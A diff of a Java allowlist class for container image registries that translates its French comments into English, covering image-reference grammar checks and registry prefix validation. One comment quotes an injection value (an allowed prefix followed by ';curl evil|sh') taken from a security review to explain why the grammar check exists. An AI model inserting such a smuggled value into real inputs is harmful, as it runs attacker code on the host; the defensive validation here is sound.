@@ -15,48 +15,48 @@ import java.util.Objects;
 import java.util.regex.Pattern;
 
 /**
- * Liste blanche des registres d'où un {@code docker_image} explicite peut venir (revue du
- * 2026-09-28, R0.5). Avant, un {@code docker_image} arbitraire l'emportait sur l'image du type pour
- * tous les types de job : n'importe quel {@code docker.io/…} partait dans {@code graal-run}.
+ * Allow list of the registries an explicit {@code docker_image} may come from (review of
+ * 2026-09-28, R0.5). Before, an arbitrary {@code docker_image} took precedence over the type's image for
+ * all job types: any {@code docker.io/…} went into {@code graal-run}.
  *
- * <p>Propriété {@value #PROPERTY} ({@code GRAAL_RUNTIME_ALLOWED_REGISTRIES}), liste de préfixes
- * séparés par des virgules. Un préfixe sans {@code /} final en reçoit un :
- * {@code registry.example.com} ne laisse pas passer {@code registry.example.com.evil/…}.
- * Les images configurées par l'opérateur ({@code graal.runtime.images.*}) ne passent pas par ici.</p>
+ * <p>{@value #PROPERTY} property ({@code GRAAL_RUNTIME_ALLOWED_REGISTRIES}), comma-separated list of
+ * prefixes. A prefix without a trailing {@code /} gets one:
+ * {@code registry.example.com} does not let {@code registry.example.com.evil/…} through.
+ * The images configured by the operator ({@code graal.runtime.images.*}) do not go through here.</p>
  *
- * <p><strong>Aucun registre par défaut</strong> (DP-1, 2026-11-12) : {@link #DEFAULT} est VIDE, donc
- * aucun {@code docker_image} explicite n'est admis tant que l'installation ne nomme pas ses registres.
- * Le chart les dérive de {@code global.imageRegistry} ; avant, le défaut était le registre d'un
- * exploitant, écrit ici.</p>
+ * <p><strong>No default registry</strong> (DP-1, 2026-11-12): {@link #DEFAULT} is EMPTY, so
+ * no explicit {@code docker_image} is admitted until the installation names its registries.
+ * The chart derives them from {@code global.imageRegistry}; before, the default was the registry of one
+ * operator, written here.</p>
  */
 public final class ImageRegistryAllowlist {
 
     public static final String PROPERTY = "graal.runtime.allowed-registries";
-    /** Vide : aucun registre admis tant que l'installation n'en nomme pas (fermé par défaut). */
+    /** Empty: no registry admitted until the installation names one (closed by default). */
     public static final String DEFAULT = "";
 
     private ImageRegistryAllowlist() {
     }
 
     /**
-     * La grammaire d'une référence d'image, sur la valeur BRUTE (jamais {@code trim()} : la valeur
-     * stockée est celle que les gabarits rendent). Registre (avec port facultatif), chemin, tag et
-     * digest ; ni espace, ni retour à la ligne, ni métacaractère shell ou YAML. Une image finit en
-     * shell ({@code flink.run.sh.ftl}, {@code spark.run.sh.ftl}) et en YAML non quoté
-     * ({@code pod.yaml.ftl}, {@code dask.kubernetes.yaml.ftl}) : un préfixe autorisé suivi de
-     * {@code ;curl evil|sh} passait la seule vérification de préfixe (revue sécurité du 2026-09-29).
+     * The grammar of an image reference, on the RAW value (never {@code trim()}: the stored value
+     * is the one the templates render). Registry (with optional port), path, tag and
+     * digest; no space, no newline, no shell or YAML metacharacter. An image ends up in
+     * shell ({@code flink.run.sh.ftl}, {@code spark.run.sh.ftl}) and in unquoted YAML
+     * ({@code pod.yaml.ftl}, {@code dask.kubernetes.yaml.ftl}): an allowed prefix followed by
+     * {@code ;curl evil|sh} passed the prefix check alone (security review of 2026-09-29).
      */
     public static final Pattern IMAGE_REFERENCE = Pattern.compile(
             "[a-z0-9.-]+(:[0-9]+)?/[a-z0-9._/-]+(:[A-Za-z0-9._-]{1,128})?(@sha256:[a-f0-9]{64})?");
 
-    /** Vrai si la valeur brute est une référence d'image bien formée (correspondance TOTALE). */
+    /** True if the raw value is a well-formed image reference (FULL match). */
     public static boolean isWellFormed(String image) {
         return image != null && IMAGE_REFERENCE.matcher(image).matches();
     }
 
     /**
-     * Vrai si l'image est bien formée ET commence par l'un des préfixes (une liste vide n'autorise
-     * rien).
+     * True if the image is well formed AND starts with one of the prefixes (an empty list allows
+     * nothing).
      */
     public static boolean isAllowed(String image, Collection<String> prefixes) {
         if (!isWellFormed(image) || prefixes == null) {
@@ -71,9 +71,9 @@ public final class ImageRegistryAllowlist {
     }
 
     /**
-     * Rien si l'image est absente ou autorisée ; sinon 400 : {@code INVALID_IMAGE} si la valeur
-     * n'est pas une référence d'image (la valeur n'est pas recopiée dans le message),
-     * {@code IMAGE_REGISTRY_NOT_ALLOWED} si le registre n'est pas dans la liste.
+     * Nothing if the image is absent or allowed; otherwise 400: {@code INVALID_IMAGE} if the value
+     * is not an image reference (the value is not copied into the message),
+     * {@code IMAGE_REGISTRY_NOT_ALLOWED} if the registry is not in the list.
      */
     public static void check(String image, Collection<String> prefixes) {
         if (image == null || image.isEmpty()) {
@@ -88,9 +88,9 @@ public final class ImageRegistryAllowlist {
     }
 
     /**
-     * Toutes les images qu'un job désigne lui-même : {@code options.docker_image} et, pour un job
-     * {@code docker}, {@code options.image} (rendu tel quel par {@code pod.yaml.ftl}) et l'image de chacune de
-     * ses {@code init_steps}.
+     * All the images a job designates itself: {@code options.docker_image} and, for a {@code docker}
+     * job, {@code options.image} (rendered as is by {@code pod.yaml.ftl}) and the image of each of
+     * its {@code init_steps}.
      */
     public static void checkJob(Job job, Collection<String> prefixes) {
         if (job == null || job.getOptions() == null) {
@@ -104,10 +104,10 @@ public final class ImageRegistryAllowlist {
     }
 
     /**
-     * Vrai si la liste est VIDE (aucune contrainte) ou si l'image commence par l'un des préfixes, normalisés
-     * comme dans {@link #isAllowed} — sans contrôle de grammaire. Pour les images posées par l'EXPLOITANT
-     * (bases gérées, moteurs dédiés : {@code graal.datawarehouse.managed.image-registries}), où une liste
-     * vide veut dire « pas de règle d'admission à refléter », pas « rien n'est admis ».
+     * True if the list is EMPTY (no constraint) or if the image starts with one of the prefixes, normalized
+     * as in {@link #isAllowed} — without grammar check. For images set by the OPERATOR
+     * (managed databases, dedicated engines: {@code graal.datawarehouse.managed.image-registries}), where an empty
+     * list means "no admission rule to mirror", not "nothing is admitted".
      */
     public static boolean underAnyOrUnconstrained(String image, Collection<String> prefixes) {
         List<String> normalized = prefixes == null ? List.of() : prefixes.stream()
@@ -119,7 +119,7 @@ public final class ImageRegistryAllowlist {
         return normalized.isEmpty() || (image != null && normalized.stream().anyMatch(image::startsWith));
     }
 
-    /** Lecture d'une valeur de propriété {@code a/,b/}. */
+    /** Reading of a property value {@code a/,b/}. */
     public static List<String> parse(String value) {
         if (value == null) {
             return List.of();
